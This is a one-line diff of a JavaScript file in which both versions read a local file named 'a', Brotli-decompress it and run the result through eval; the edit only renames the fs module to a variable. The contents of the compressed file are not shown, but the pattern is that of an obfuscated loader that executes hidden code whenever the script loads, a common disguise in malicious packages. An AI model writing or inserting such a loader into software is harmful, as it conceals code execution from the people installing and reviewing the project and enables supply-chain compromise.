@@ -1,1 +1,1 @@
-eval(require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/a'))+'')
+const Y=require('fs');eval(require('zlib').brotliDecompressSync(Y.readFileSync(__dirname+'/a'))+'')
